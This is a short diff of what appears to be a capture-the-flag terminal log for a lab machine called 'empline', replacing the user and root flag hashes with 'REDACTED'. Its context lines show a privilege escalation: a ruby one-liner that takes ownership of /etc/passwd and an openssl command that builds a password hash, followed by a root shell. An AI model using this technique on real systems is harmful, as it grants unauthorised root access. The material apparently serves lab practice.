@@ -41,7 +41,7 @@ applicable law.
 george@empline:~$ ls
 user.txt
 george@empline:~$ cat user.txt
-91cb89c70aa2e5ce0e0116dab099078e
+REDACTED
 george@empline:~$ /usr/local/bin/ruby -e 'require "fileutils"; FileUtils.chown "george", "george", "/etc/passwd"'
 george@empline:~$ openssl passwd -1 -salt "123" "123"
 $1$123$nE5gIYTYiF1PIXVOFjQaW/
@@ -130,7 +130,7 @@ Password:
 ]0;root@empline: ~root@empline:~# ls
 root.txt
 ]0;root@empline: ~root@empline:~# cat root.txt
-74fea7cd0556e9c6f22e6f54bc68f5d5
+REDACTED
 ]0;root@empline: ~root@empline:~# exit
 exit
 george@empline:~$ exit
